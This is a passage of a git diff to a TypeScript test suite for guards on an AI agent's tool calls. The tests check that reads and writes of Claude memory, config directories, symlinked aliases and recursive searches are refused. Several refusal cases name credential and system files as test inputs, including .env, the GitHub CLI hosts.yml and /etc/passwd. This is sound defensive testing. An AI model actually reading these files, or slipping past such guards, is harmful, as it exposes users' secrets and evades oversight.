@@ -13,6 +13,7 @@ import {
   RunId,
   ThreadId,
   ProviderDriverKind,
+  SecretProviderId,
 } from "@t3tools/contracts";
 import * as Schema from "effect/Schema";
 import * as DateTime from "effect/DateTime";
@@ -46,15 +47,16 @@ import {
   autoInteractionAllowsCompletion,
   autoInteractionPermitsCoordinatorWork,
   makeAutoWebBarrier,
+  makeAutoWebMemory,
   type AutoWebBarrierOptions,
   type AutoWebRefusalReport,
 } from "./autoOutcome.ts";
-import { claudeProjectFolder } from "./autoMemory.ts";
 import {
   AWS_READ_ONLY_GETS,
   AWS_READ_ONLY_OPERATIONS,
   isReadOnlyShellCommand,
 } from "./readOnlyShell.ts";
+import { instanceClaudeConfigDirs } from "./readRoots.ts";
 
 const decodeItem = Schema.decodeUnknownSync(OrchestrationV2TurnItem);
 
@@ -180,7 +182,7 @@ describe("Auto coordination tools", () => {
 });
 
 describe("Auto consult turn, connector calls", () => {
-  const guardOf = (action: "consult" | "blocked", memoryRoot?: string) =>
+  const guardOf = (action: "consult" | "blocked") =>
     autoAnswerGuardFor(
       {
         taskId: NodeId.make("task"),
@@ -193,9 +195,6 @@ describe("Auto consult turn, connector calls", () => {
       ATTACHMENTS,
       SCRATCH_STATE,
       { userFiles: true },
-      undefined,
-      undefined,
-      memoryRoot,
     )!;
   const reads = [
     "mcp__claude_ai_Slack__slack_read_thread",
@@ -234,12 +233,13 @@ describe("Auto consult turn, connector calls", () => {
     }
   });
 
-  it("#694/AC-1 the guard and the post-turn check agree on a memory read", async () => {
-    const memoryRoot = NodePath.join(FIXTURE_HOME, ".claude", "projects");
+  it("#698/AC-2 refuses direct and relayed memory reads in consult turns", async () => {
     const name = "mcp__ai-memory__memory_query";
     for (const [toolName, input] of calls(name)) {
-      expect(isAutoSpecialistAction(item(toolName, input), { memoryRoot }), toolName).toBe(false);
-      expect(await guardOf("consult", memoryRoot)(toolName, input), toolName).toBe(null);
+      expect(isAutoSpecialistAction(item(toolName, input)), toolName).toBe(true);
+      expect(await guardOf("consult")(toolName, input), toolName).toBe(
+        AUTO_RESTRICTED_WRITE_REFUSAL,
+      );
     }
   });
 
@@ -270,7 +270,7 @@ describe("Auto consult turn, connector calls", () => {
 const restrictedGuardOf = (
   action: "consult" | "blocked",
   cwd: string | null,
-  memoryRoot?: string,
+  claudeConfigDirs?: ReadonlyArray<string> | null,
 ) =>
   autoAnswerGuardFor(
     {
@@ -286,7 +286,7 @@ const restrictedGuardOf = (
     { userFiles: true },
     undefined,
     undefined,
-    memoryRoot,
+    claudeConfigDirs,
   )!;
 
 const claudeItem = (toolName: string, input: unknown) =>
@@ -295,6 +295,8 @@ const claudeItem = (toolName: string, input: unknown) =>
 describe("Auto consult turn, built-in reads", () => {
   const PROJECTS = NodePath.join(FIXTURE_HOME, ".claude", "projects");
   const MEMORY_INDEX = NodePath.join(PROJECTS, "acme", "memory", "MEMORY.md");
+  const PREFERENCE = NodePath.join(NodePath.dirname(ATTACHMENTS), "owned-memory-enabled");
+  const OWNED = NodePath.join(NodePath.dirname(ATTACHMENTS), "owned-memory", "page.md");
   const TRANSCRIPT = NodePath.join(PROJECTS, "acme", "session.jsonl");
   const HOSTS = NodePath.join(FIXTURE_HOME, ".config", "gh", "hosts.yml");
   const PLAIN = NodePath.join(fixtureBase, "elsewhere", "plain.md");
@@ -308,6 +310,8 @@ describe("Auto consult turn, built-in reads", () => {
       NodePath.join(CHECKOUT, ".env"),
       NodePath.join(ATTACHMENTS, "shot.txt"),
       MEMORY_INDEX,
+      OWNED,
+      PREFERENCE,
       TRANSCRIPT,
       HOSTS,
       PLAIN,
@@ -316,6 +320,7 @@ describe("Auto consult turn, built-in reads", () => {
       NodeFS.writeFileSync(file, "fixture\n");
     }
     NodeFS.symlinkSync(NodePath.join(CHECKOUT, ".env"), NodePath.join(CHECKOUT, "src", "settings"));
+    NodeFS.symlinkSync(OWNED, NodePath.join(CHECKOUT, "src", "page"));
     NodeFS.symlinkSync(HOSTS, NodePath.join(CHECKOUT, "src", "hosts"));
     NodeFS.symlinkSync(FIXTURE_HOME, NodePath.join(CHECKOUT, "src", "to-home"));
   });
@@ -353,7 +358,10 @@ describe("Auto consult turn, built-in reads", () => {
     read("a link to a home configuration", () => "src/hosts"),
     read("a .git file", () => ".git/config"),
     read("a transcript", () => TRANSCRIPT),
-    read("a memory file without a memory folder", () => MEMORY_INDEX),
+    read("a private Claude memory file", () => MEMORY_INDEX),
+    read("#430/AC-8 the owned memory preference", () => PREFERENCE),
+    read("an owned memory file", () => OWNED),
+    read("a link to owned memory", () => "src/page"),
     read("a home configuration", () => "~/.config/gh/hosts.yml"),
     read("the Library folder", () => "~/Library/Preferences/a.plist"),
     read("a system file", () => "/etc/passwd"),
@@ -419,11 +427,290 @@ describe("Auto consult turn, built-in reads", () => {
     },
   );
 
-  it("#701/AC-1 reads a memory file only where the run was offered its memory folder", async () => {
-    const input = { file_path: MEMORY_INDEX };
-    expect(await restrictedGuardOf("consult", CHECKOUT, PROJECTS)("Read", input)).toBeNull();
-    const options = { cwd: CHECKOUT, memoryRoot: PROJECTS };
-    expect(isAutoSpecialistAction(claudeItem("Read", input), options)).toBe(false);
+  it("#698/AC-2 protects the server state directory even inside a checkout", async () => {
+    const state = NodePath.join(CHECKOUT, "state");
+    const attachmentsDir = NodePath.join(state, "attachments");
+    const input = { path: state, pattern: "x" };
+    const guard = makeAutoAnswerGuard(CHECKOUT, noChildren, { attachmentsDir });
+    expect(await guard("Grep", input)).toBeTypeOf("string");
+    expect(
+      isAutoSpecialistAction(claudeItem("Grep", input), { cwd: CHECKOUT, attachmentsDir }),
+    ).toBe(true);
+  });
+
+  describe("#698/AC-2 Claude projects linked into a checkout", () => {
+    const checkout = NodePath.join(fixtureBase, "nested-config");
+    const account = NodePath.join(checkout, "account");
+    const projects = NodePath.join(account, "projects");
+    const index = NodePath.join(projects, "acme", "memory", "MEMORY.md");
+    const home = NodePath.join(fixtureBase, "linked-home");
+
+    const shellItem = (input: string) =>
+      decodeItem({ ...claudeItem("Bash", input), type: "command_execution", input, exitCode: 0 });
+
+    beforeAll(() => {
+      NodeFS.mkdirSync(NodePath.dirname(index), { recursive: true });
+      NodeFS.mkdirSync(NodePath.join(checkout, ".git"));
+      NodeFS.mkdirSync(home);
+      NodeFS.writeFileSync(index, "fixture\n");
+      NodeFS.writeFileSync(NodePath.join(account, "public.md"), "fixture\n");
+      NodeFS.symlinkSync(NodePath.join(account, "public.md"), NodePath.join(projects, "out"));
+      NodeFS.symlinkSync(account, NodePath.join(home, ".claude"));
+      NodeFS.symlinkSync(index, NodePath.join(checkout, "note"));
+      NodeFS.symlinkSync(account, NodePath.join(checkout, "alias"));
+    });
+
+    it("protects custom Claude homes from the host and each instance", async () => {
+      const driver = ProviderDriverKind.make("claudeAgent");
+      const previous = process.env.CLAUDE_CONFIG_DIR;
+      try {
+        for (const [source, instances] of [
+          ["host", []],
+          ["homePath", [{ driver, config: { homePath: account } }]],
+          [
+            "environment",
+            [
+              {
+                driver,
+                environment: [{ name: "CLAUDE_CONFIG_DIR", value: "alias", sensitive: false }],
+              },
+            ],
+          ],
+        ] as const) {
+          vi.stubEnv("CLAUDE_CONFIG_DIR", source === "host" ? "alias" : undefined);
+          const claudeConfigDirs = instanceClaudeConfigDirs(instances, FIXTURE_HOME);
+          const options = { cwd: checkout, home: FIXTURE_HOME, claudeConfigDirs };
+          const guards = [
+            makeAutoAnswerGuard(checkout, noChildren, options),
+            restrictedGuardOf("consult", checkout, claudeConfigDirs),
+            restrictedGuardOf("blocked", checkout, claudeConfigDirs),
+          ];
+          for (const guard of guards) {
+            expect(await guard("Bash", { command: "cat note" }), source).toBeTypeOf("string");
+            expect(await guard("Read", { file_path: index }), source).toBeTypeOf("string");
+            expect(await guard("Bash", { command: "cat account/public.md" })).toBeNull();
+            expect(await guard("Read", { file_path: "account/public.md" })).toBeNull();
+          }
+          expect(hasAutoSpecialistAction([shellItem("cat note")], options)).toBe(true);
+          expect(hasAutoSpecialistAction([shellItem("cat account/public.md")], options)).toBe(
+            false,
+          );
+          expect(
+            hasAutoSpecialistAction(
+              [claudeItem("Read", { file_path: "account/public.md" })],
+              options,
+            ),
+          ).toBe(false);
+        }
+      } finally {
+        vi.stubEnv("CLAUDE_CONFIG_DIR", previous);
+      }
+    });
+
+    it("uses the last Windows spelling of the config directory, including a secret reference", async () => {
+      const driver = ProviderDriverKind.make("claudeAgent");
+      const plain = { name: "CLAUDE_CONFIG_DIR", value: "known", sensitive: false };
+      const hidden = {
+        name: "Claude_Config_Dir",
+        value: { provider: SecretProviderId.make("fixture"), reference: "config-dir" },
+        sensitive: true,
+      };
+      const instances = [{ driver, environment: [plain, hidden] }];
+      const claudeConfigDirs = instanceClaudeConfigDirs(instances, home, true);
+      expect.soft(claudeConfigDirs).toBeNull();
+      expect(instanceClaudeConfigDirs(instances, home, false)).toEqual(["known"]);
+      expect(
+        instanceClaudeConfigDirs([{ driver, environment: [hidden, plain] }], home, true),
+      ).toEqual(["known"]);
+      const options = { cwd: checkout, home: FIXTURE_HOME, claudeConfigDirs };
+      const guard = makeAutoAnswerGuard(checkout, noChildren, options);
+      for (const [tool, input] of [
+        ["Read", { file_path: "account/public.md" }],
+        ["Grep", { path: "account", pattern: "x" }],
+        ["Glob", { path: "account", pattern: "*.md" }],
+      ] as const) {
+        expect.soft(await guard(tool, input)).toBeTypeOf("string");
+        expect.soft(isAutoSpecialistAction(claudeItem(tool, input), options)).toBe(true);
+      }
+    });
+
+    it("refuses reads when a secret reference hides the Claude config directory", async () => {
+      const claudeConfigDirs = instanceClaudeConfigDirs(
+        [
+          {
+            driver: ProviderDriverKind.make("claudeAgent"),
+            environment: [
+              {
+                name: "CLAUDE_CONFIG_DIR",
+                value: { provider: SecretProviderId.make("fixture"), reference: "config-dir" },
+                sensitive: true,
+              },
+            ],
+          },
+        ],
+        FIXTURE_HOME,
+      );
+      const options = { cwd: checkout, home: FIXTURE_HOME, claudeConfigDirs };
+      const command = "cat account/public.md";
+      const input = { file_path: "account/public.md" };
+      for (const guard of [
+        makeAutoAnswerGuard(checkout, noChildren, options),
+        restrictedGuardOf("consult", checkout, claudeConfigDirs),
+        restrictedGuardOf("blocked", checkout, claudeConfigDirs),
+      ]) {
+        expect.soft(await guard("Bash", { command: "pwd" })).toBeTypeOf("string");
+        expect(await guard("Bash", { command })).toBeTypeOf("string");
+        expect(await guard("Read", input)).toBeTypeOf("string");
+      }
+      expect(hasAutoSpecialistAction([shellItem(command)], options)).toBe(true);
+      expect(hasAutoSpecialistAction([claudeItem("Read", input)], options)).toBe(true);
+      expect.soft(hasAutoSpecialistAction([shellItem("pwd")], options)).toBe(true);
+      const search = decodeItem({
+        ...claudeItem("Grep", {}),
+        type: "file_search",
+        query: "billing",
+      });
+      expect(isAutoSpecialistAction(search, options)).toBe(true);
+      expect(claudeConfigDirs).toBeNull();
+    });
+
+    it.each([
+      ["Bash", "Team Files", "Public Files"],
+      ["Monitor", "Team Files", "Public Files"],
+      ["Bash", "Team's Files", "Teams Files"],
+      ["Monitor", "Team's Files", "Teams Files"],
+      ["Bash", "Team's", "Teams"],
+      ["Monitor", "Team's", "Teams"],
+      ["Bash", "Team&Files", "TeamFiles"],
+      ["Monitor", "Team&Files", "TeamFiles"],
+      ["Bash", "./-name", "./-names"],
+      ["Monitor", "./-name", "./-names"],
+    ] as const)(
+      "#698/AC-2 protects quoted search roots before and after %s for %s",
+      async (tool, folder, publicFolder) => {
+        const options = {
+          cwd: checkout,
+          home,
+          claudeConfigDirs: [NodePath.join(checkout, folder, "Account")],
+          requestedOperationalAction: true,
+        };
+        const guard = makeAutoAnswerGuard(checkout, noChildren, options);
+        const barrier = makeAutoWebBarrier({
+          ...options,
+          personTexts: async () => [],
+          correlationId: "fixture",
+          report: () => {},
+        });
+        const input = { command: `rg billing "${folder}"` };
+        const publicInput = { command: `rg billing '${publicFolder}'` };
+        expect(await guard(tool, input)).toBeTypeOf("string");
+        expect(await guard(tool, publicInput)).toBeNull();
+        const actionOptions = { ...options, answer: options };
+        expect(isAutoSpecialistAction(claudeItem(tool, input), actionOptions)).toBe(true);
+        expect(isAutoSpecialistAction(claudeItem(tool, publicInput), actionOptions)).toBe(false);
+        const query = "orchid tiger ninety one";
+        barrier.observer.toolResult(tool, input, { stdout: query });
+        expect(await barrier.guard()("WebSearch", { query })).toContain("check: memory");
+        const publicQuery = "purple tulip sixty three";
+        barrier.observer.toolResult(tool, publicInput, { stdout: publicQuery });
+        expect(await barrier.guard()("WebSearch", { query: publicQuery })).toBeNull();
+      },
+    );
+
+    async function checkImplicitSearch(
+      command: string,
+      publicCommand: string,
+      shellPaths: NodePath.PlatformPath = NodePath,
+    ) {
+      const options = { cwd: checkout, home, requestedOperationalAction: true, shellPaths };
+      const input = { command };
+      const guard = makeAutoAnswerGuard(checkout, noChildren, options);
+      expect(await guard("Bash", input)).toBeTypeOf("string");
+      expect(isAutoSpecialistAction(shellItem(command), { ...options, answer: options })).toBe(
+        true,
+      );
+      const barrier = makeAutoWebBarrier({
+        ...options,
+        personTexts: async () => [],
+        correlationId: "fixture",
+        report: () => {},
+      });
+      const query = "orchid tiger ninety one";
+      barrier.observer.toolResult("Monitor", input, { stdout: query });
+      expect(await barrier.guard()("WebSearch", { query })).toContain("check: memory");
+      const publicInput = { command: publicCommand };
+      expect(await guard("Bash", publicInput)).toBeNull();
+      expect(
+        isAutoSpecialistAction(shellItem(publicCommand), { ...options, answer: options }),
+      ).toBe(false);
+      const publicQuery = "purple tulip sixty three";
+      barrier.observer.toolResult("Monitor", publicInput, { stdout: publicQuery });
+      expect(await barrier.guard()("WebSearch", { query: publicQuery })).toBeNull();
+    }
+
+    it.each(["rg --hidden billing", "grep -R billing", "rg -g '*.md' 'billing report' | head"])(
+      "#698/AC-2 protects an implicit recursive search before and after execution: %s",
+      async (command) => {
+        await checkImplicitSearch(command, "rg billing src");
+      },
+    );
+
+    it.each([
+      "rg.exe billing",
+      "GREP.EXE -R billing",
+      "C:/bin/RG.EXE billing",
+      String.raw`C:\bin\GREP.EXE -R billing`,
+    ])(
+      "#698/AC-2 protects implicit Windows searches before and after execution: %s",
+      async (command) => {
+        await checkImplicitSearch(command, command + " src", NodePath.win32);
+      },
+    );
+
+    it("refuses the file, its aliases and searches above the projects folder", async () => {
+      vi.stubEnv("HOME", home);
+      try {
+        const calls = [
+          ["Read", { file_path: index }],
+          ["Read", { file_path: "~/.claude/projects/acme/memory/MEMORY.md" }],
+          ["Read", { file_path: "note" }],
+          ["Read", { file_path: "account/projects/out" }],
+          ["Grep", { pattern: "x", path: account }],
+          ["Glob", { pattern: "**/*.md", path: "alias" }],
+          ["Grep", { pattern: "x" }],
+        ] as const;
+        const guards = [
+          makeAutoAnswerGuard(checkout, noChildren, { home }),
+          restrictedGuardOf("consult", checkout),
+          restrictedGuardOf("blocked", checkout),
+        ];
+        for (const command of [
+          "cat account/projects/acme/memory/MEMORY.md",
+          "cat note",
+          "cat account/projects/out",
+          "ls alias",
+          "ls account",
+          "ls .",
+          "ls",
+        ]) {
+          for (const guard of guards)
+            expect.soft(await guard("Bash", { command }), command).toBeTypeOf("string");
+          expect
+            .soft(isAutoSpecialistAction(shellItem(command), { cwd: checkout, home }), command)
+            .toBe(true);
+        }
+        for (const guard of guards)
+          expect(await guard("Bash", { command: "cat account/public.md" })).toBeNull();
+        for (const [name, input] of calls) {
+          for (const guard of guards) expect(await guard(name, input)).toBeTypeOf("string");
+          expect(isAutoSpecialistAction(claudeItem(name, input), { cwd: checkout, home })).toBe(
+            true,
+          );
+        }
+      } finally {
+        vi.stubEnv("HOME", FIXTURE_HOME);
+      }
+    });
   });
 
   it("#701/AC-1 refuses a search of no directory", async () => {
@@ -465,6 +752,7 @@ describe("Auto consult turn, Codex connector calls", () => {
     "slack.",
     "a__b.search",
     "ai-memory.memory_query",
+    "ai-memory.memory_read_page",
   ])("#701/AC-2 counts %s as work", (name) => {
     expect(isAutoSpecialistAction(codexCall(name))).toBe(true);
   });
@@ -926,8 +1214,6 @@ const ALLOWED_CALLS: ReadonlyArray<Call> = [
   ["mcp__ahrena-code__ahrena_environment_links", {}],
   ["mcp__ahrena-code__device_list", {}],
   ["mcp__ahrena-code__device_screenshot", {}],
-  ["Write", { file_path: "/home/u/.claude/projects/p/memory/MEMORY.md", content: "x" }],
-  ["Edit", { file_path: "~/.claude/projects/p/memory/user.md" }],
 ];
 
 // Destructive or outward-facing: it runs only when the decision records that the person asked.
@@ -1153,7 +1439,6 @@ describe("#662 Auto answer turn guard", () => {
         undefined,
         undefined,
         undefined,
-        undefined,
         localEnvironmentId,
       )!;
     const delegateHere = (localEnvironmentId?: string) =>
@@ -1169,20 +1454,19 @@ describe("#662 Auto answer turn guard", () => {
   });
 
   it.each(["settings.json", "hooks/h.py"])(
-    "asks for an edit of %s in a config directory not named .claude, and not of its memory",
+    "asks for an edit of %s in a config directory not named .claude, and always refuses its memory",
     async (file) => {
       const config = NodeFS.mkdtempSync(NodePath.join(NodeOS.tmpdir(), "claude-config-"));
       NodeFS.mkdirSync(`${config}/projects/p/memory`, { recursive: true });
       const guard = makeAutoAnswerGuard(CHECKOUT, noChildren, {
         ...WRITE_ROOTS,
         requestedOperationalAction: false,
-        memoryRoot: `${config}/projects`,
-        memoryProject: "p",
+        claudeConfigDirs: [config],
       });
       expect(await guard("Edit", { file_path: `${config}/${file}` })).toBe(AUTO_ANSWER_REFUSAL);
       expect(
         await guard("Edit", { file_path: `${config}/projects/p/memory/MEMORY.md` }),
-      ).toBeNull();
+      ).toBeTypeOf("string");
       NodeFS.rmSync(config, { recursive: true, force: true });
     },
   );
@@ -1399,6 +1683,61 @@ describe("Auto specialist action, files written for the user", () => {
     });
   const written = (path: string) =>
     fileChange(NodePath.basename(path), [{ operation: "create", path }]);
+
+  it("#698/AC-2 denies unknown Claude write roots before execution and in recorded actions", async () => {
+    const options = { ...OPTIONS, claudeConfigDirs: null, requestedOperationalAction: true };
+    const barrier = makeAutoWebBarrier({
+      ...options,
+      personTexts: async () => [],
+      correlationId: "fixture",
+      report: () => {},
+    });
+    const guards = [
+      makeAutoAnswerGuard(SCRATCH, noChildren, options),
+      restrictedGuardOf("consult", SCRATCH, null),
+      restrictedGuardOf("blocked", SCRATCH, null),
+      barrier.guard(),
+    ];
+    const path = NodePath.join(FIXTURE_HOME, "Documents", "note.md");
+    const args = {
+      htmlPath: NodePath.join(FIXTURE_HOME, "Documents", "page.html"),
+      outputPath: NodePath.join(FIXTURE_HOME, "Downloads", "note.pdf"),
+      format: "pdf",
+    };
+    const exports = [
+      ["mcp__ahrena-code__html_export", args],
+      ["mcp__ahrena-code__tool_call", { name: "html_export", arguments: args }],
+    ] as const;
+    const calls = [
+      ["Write", { file_path: path }],
+      ["Edit", { file_path: path }],
+      ["MultiEdit", { file_path: path }],
+      ["NotebookEdit", { notebook_path: path }],
+      ...exports,
+    ] as const;
+    for (const guard of guards) {
+      for (const [name, input] of calls)
+        expect.soft(await guard(name, input), name).toBeTypeOf("string");
+      expect(await guard("mcp__slack__search", { query: "fixture" })).toBeNull();
+    }
+    const answer = { requestedOperationalAction: true };
+    for (const [name, input] of calls)
+      expect
+        .soft(isAutoSpecialistAction(claudeItem(name, input), { ...options, answer }), name)
+        .toBe(true);
+    expect.soft(isAutoSpecialistAction(written(path), { ...options, answer })).toBe(true);
+
+    const known = { ...OPTIONS, claudeConfigDirs: [NodePath.join(FIXTURE_HOME, "Account")] };
+    const guard = () => makeAutoAnswerGuard(SCRATCH, noChildren, known);
+    expect.soft(isAutoSpecialistAction(written(path), options)).toBe(true);
+    expect(isAutoSpecialistAction(written(path), known)).toBe(false);
+    for (const [name, input] of exports) {
+      expect.soft(isAutoSpecialistAction(claudeItem(name, input), options)).toBe(true);
+      expect(isAutoSpecialistAction(claudeItem(name, input), known)).toBe(false);
+      expect(await guard()(name, input)).toBeNull();
+    }
+    expect(await guard()("Write", { file_path: path })).toBeNull();
+  });
 
   // The same check runs under consult, blocked and administrative coordination.
   it("#494/AC-1 does not count a file change whose every path is in a write root", () => {
@@ -2221,419 +2560,43 @@ describe("Auto restricted turn, html_export", () => {
   });
 });
 
-// The Claude account's projects folder; Auto's memory is each project's `memory` folder.
-describe("Auto memory, the guard and the post-turn check", () => {
-  const PROJECTS = NodePath.join(fixtureBase, "account", "projects");
-  const MEMORY = NodePath.join(PROJECTS, "acme-app", "memory");
-  const INDEX = NodePath.join(MEMORY, "MEMORY.md");
-  const TRANSCRIPT = NodePath.join(PROJECTS, "acme-app", "session-1.jsonl");
-  const OUTSIDE = NodePath.join(fixtureBase, "elsewhere");
-  const OTHER_MEMORY = NodePath.join(PROJECTS, "other-app", "memory");
-  const OTHER_INDEX = NodePath.join(OTHER_MEMORY, "MEMORY.md");
-  const MEMORY_ROOT = { memoryRoot: PROJECTS, memoryProject: "acme-app" };
-  const AI_MEMORY = "mcp__ai-memory__";
+it.each([
+  ["Write", { file_path: "/home/u/.claude/projects/p/memory/MEMORY.md", content: "x" }],
+  ["Edit", { file_path: "~/.claude/projects/p/memory/user.md" }],
+] as const)("#698/AC-2 rejects %s on Claude memory even when requested", async (name, input) => {
+  const options = { requestedOperationalAction: true };
+  expect(await makeAutoAnswerGuard(CHECKOUT, noChildren, options)(name, input)).toBeTypeOf(
+    "string",
+  );
+  expect(isAutoSpecialistAction(claudeItem(name, input), { cwd: CHECKOUT, answer: options })).toBe(
+    true,
+  );
+});
 
-  beforeAll(() => {
-    NodeFS.mkdirSync(MEMORY, { recursive: true });
-    NodeFS.writeFileSync(INDEX, "- [Note](note.md)\n");
-    NodeFS.mkdirSync(OTHER_MEMORY, { recursive: true });
-    NodeFS.writeFileSync(OTHER_INDEX, "- [Other](other.md)\n");
-    NodeFS.symlinkSync(OTHER_MEMORY, NodePath.join(MEMORY, "to-other-memory"));
-    NodeFS.writeFileSync(TRANSCRIPT, "{}\n");
-    NodeFS.writeFileSync(NodePath.join(OUTSIDE, "notes.md"), "outside\n");
-    NodeFS.symlinkSync(OUTSIDE, NodePath.join(MEMORY, "to-outside"));
-    NodeFS.symlinkSync(TRANSCRIPT, NodePath.join(MEMORY, "to-transcript.md"));
-  });
-
-  const answerGuard = () =>
-    makeAutoAnswerGuard(CHECKOUT, noChildren, { ...WRITE_ROOTS, ...MEMORY_ROOT });
-  const plainGuard = () => makeAutoAnswerGuard(CHECKOUT, noChildren, WRITE_ROOTS);
-  const restrictedGuard = (action: "consult" | "blocked") => {
-    const guard = autoAnswerGuardFor(
-      {
-        taskId: NodeId.make("task"),
-        kind: "status" as const,
-        runtimeDecision: {
-          requestId: MessageId.make("message-1"),
-          action,
-          context: "Runtime decision.",
-        },
-      },
-      "message-1",
-      CHECKOUT,
-      noChildren,
-      ATTACHMENTS,
-      SCRATCH_STATE,
-      { userFiles: true },
-      undefined,
-      undefined,
-      PROJECTS,
-      "acme-app",
-    );
-    if (guard === undefined) throw new Error(`no guard installed for a ${action} turn`);
-    return guard;
-  };
-
-  const lookup = (name: string, input: unknown = {}) => ({ name, input });
-  const relayed = (target: string) =>
-    lookup("mcp__ahrena-code__tool_call", { name: target, arguments: {} });
-
-  // A call Auto may make with the memory, and the item the turn records for it.
-  const fileChange = (operation: string, path: string, ref = claudeRef) =>
-    decodeItem({
-      ...item("task_status"),
-      nativeItemRef: ref,
-      type: "file_change",
-      fileName: NodePath.basename(path),
-      changes: [{ operation, path }],
+describe("#698/AC-2 Auto cannot authorize memory by tool name", () => {
+  it.each([
+    "mcp__ai-memory__memory_query",
+    "mcp__ahrena-code__memory_read_page",
+    "mcp__plugin_ai-memory_ai-memory__memory_read_page",
+    "mcp__other__memory_read_page",
+    "mcp__ai-memory__memory_write_page",
+  ])("rejects %s directly and through tool_call", async (name) => {
+    const guard = makeAutoAnswerGuard(CHECKOUT, noChildren, {
+      ...WRITE_ROOTS,
+      requestedOperationalAction: true,
     });
-  const command = (input: string) =>
-    decodeItem({
-      ...item("task_status"),
-      nativeItemRef: claudeRef,
-      type: "command_execution",
-      input,
-      exitCode: 0,
-    });
-  const tool = (call: { name: string; input: unknown }) =>
-    decodeItem({ ...item(call.name, call.input), nativeItemRef: claudeRef });
-  const OPTIONS = { cwd: CHECKOUT, ...WRITE_ROOTS, ...MEMORY_ROOT };
-
-  interface Case {
-    readonly label: string;
-    readonly call: { name: string; input: unknown };
-    readonly done: ReturnType<typeof tool>;
-    // The guard of a consult or blocked turn is built without the test's temporary-directory root, so
-    // the process temporary directory, where this fixture lives, is a write root there.
-    readonly writableInTmp?: true;
-    // A direct answer runs it with no ask. Every other turn still refuses it.
-    readonly liftedOnAnswer?: true;
-  }
-  const lifted = (refusedCase: Case): Case => ({ ...refusedCase, liftedOnAnswer: true });
-  const read = (path: string): Case => ({
-    label: `Read of ${path}`,
-    call: lookup("Read", { file_path: path }),
-    done: tool(lookup("Read", { file_path: path })),
-  });
-  const shell = (text: string): Case => ({
-    label: `Bash ${text}`,
-    call: lookup("Bash", { command: text }),
-    done: command(text),
-  });
-  const write = (name: string, path: string, operation: string): Case => ({
-    label: `${name} of ${path}`,
-    call: lookup(name, { file_path: path }),
-    done: fileChange(operation, path),
-  });
-  const mcp = (target: string, direct: boolean): Case => ({
-    label: `${direct ? "" : "relayed "}${target}`,
-    call: direct ? lookup(target) : relayed(target),
-    done: tool(direct ? lookup(target) : relayed(target)),
-  });
-
-  const allowed: ReadonlyArray<Case> = [
-    read(INDEX),
-    shell(`cat ${INDEX}`),
-    shell(`head -n 5 ${INDEX}`),
-    shell(`wc -l ${INDEX} ${NodePath.join(MEMORY, "note.md")}`),
-    read(OTHER_INDEX),
-    shell(`cat ${OTHER_INDEX}`),
-    write("Write", INDEX, "create"),
-    write("Edit", INDEX, "edit"),
-    write("Write", NodePath.join(MEMORY, "feedback_new.md"), "create"),
-    write("Edit", NodePath.join(MEMORY, "feedback_new.md"), "edit"),
-    ...[
-      "memory_query",
-      "memory_read_page",
-      "memory_recent",
-      "memory_briefing",
-      "memory_explore",
-      "memory_status",
-      "memory_handoff_list",
-      "memory_message_list",
-      "memory_read_session_observations",
-    ].flatMap((name) => [mcp(`${AI_MEMORY}${name}`, true), mcp(`${AI_MEMORY}${name}`, false)]),
-  ];
-
-  const refused: ReadonlyArray<Case> = [
-    lifted(shell(`cat ${TRANSCRIPT}`)),
-    lifted(shell(`cat ${MEMORY}/../session-1.jsonl`)),
-    lifted(shell(`cat ${NodePath.join(MEMORY, "to-transcript.md")}`)),
-    lifted(shell(`cat ${NodePath.join(MEMORY, "to-outside", "notes.md")}`)),
-    lifted(shell(`cat ${NodePath.join(OUTSIDE, "notes.md")}`)),
-    lifted(shell(`ls ${MEMORY}`)),
-    lifted(shell(`cat ${INDEX} > ${NodePath.join(OUTSIDE, "copy.md")}`)),
-    write("Write", TRANSCRIPT, "create"),
-    write("Edit", TRANSCRIPT, "edit"),
-    write("Edit", `${MEMORY}/../session-1.jsonl`, "edit"),
-    write("Write", `${MEMORY}/new/../../session-1.jsonl`, "create"),
-    {
-      ...write("Write", NodePath.join(MEMORY, "to-outside", "new.md"), "create"),
-      writableInTmp: true,
-    },
-    write("Edit", NodePath.join(MEMORY, "to-transcript.md"), "edit"),
-    lifted({ ...write("Write", NodePath.join(OUTSIDE, "a.md"), "create"), writableInTmp: true }),
-    {
-      ...write("Write", NodePath.join(PROJECTS, "acme-app", "memory.md"), "create"),
-      writableInTmp: true,
-    },
-    lifted(write("Write", NodePath.join(CHECKOUT, "src", "a.ts"), "create")),
-    write("Edit", OTHER_INDEX, "edit"),
-    { ...write("Write", NodePath.join(OTHER_MEMORY, "planted.md"), "create"), writableInTmp: true },
-    write("Edit", NodePath.join(MEMORY, "to-other-memory", "MEMORY.md"), "edit"),
-    {
-      ...write("Write", NodePath.join(MEMORY, "to-other-memory", "planted.md"), "create"),
-      writableInTmp: true,
-    },
-    ...[
-      "memory_write_page",
-      "memory_patch_page",
-      "memory_write_pages_batch",
-      "memory_delete_page",
-      "memory_restore_page",
-      "memory_message_send",
-      "memory_handoff_begin",
-      "memory_feedback",
-    ].flatMap((name) => [mcp(`${AI_MEMORY}${name}`, true), mcp(`${AI_MEMORY}${name}`, false)]),
-    mcp("mcp__other-server__memory_query", true),
-    mcp("mcp__other-server__memory_query", false),
-    mcp("mcp__plugin_anything_ai-memory__memory_query", true),
-    mcp("mcp__plugin_anything_ai-memory__memory_query", false),
-  ];
-
-  // Without a memory folder a direct answer still asks for the ai-memory tools whose verb is not a
-  // read; shell reads and file writes run with no ask.
-  const guardedBefore = ({ call, label }: Case): boolean =>
-    call.name.startsWith("mcp__") && !/memory_read_(page|session_observations)$/.test(label);
-
-  describe("a direct-answer turn", () => {
-    it.each(allowed)("#532/AC-3 #532/AC-4 lets the guard pass $label", async ({ call }) => {
-      expect(await answerGuard()(call.name, call.input)).toBeNull();
-    });
-
-    it.each(refused.filter(({ liftedOnAnswer }) => !liftedOnAnswer))(
-      "#532/AC-5 keeps the guard refusing $label",
-      async ({ call }) => {
-        expect(await answerGuard()(call.name, call.input)).toBeTypeOf("string");
-      },
-    );
-
-    it.each(refused.filter(({ liftedOnAnswer }) => liftedOnAnswer))(
-      "#662 runs $label with no ask",
-      async ({ call }) => {
-        expect(await answerGuard()(call.name, call.input)).toBeNull();
-      },
-    );
-
-    it.each(allowed.filter(guardedBefore))(
-      "#532/AC-5 refuses $label when the turn has no memory folder, as before",
-      async ({ call }) => {
-        expect(await plainGuard()(call.name, call.input)).toBeTypeOf("string");
-      },
-    );
-
-    it("#532/AC-5 refuses a memory write when the turn does not know its own project", async () => {
-      const guard = makeAutoAnswerGuard(CHECKOUT, noChildren, {
-        ...WRITE_ROOTS,
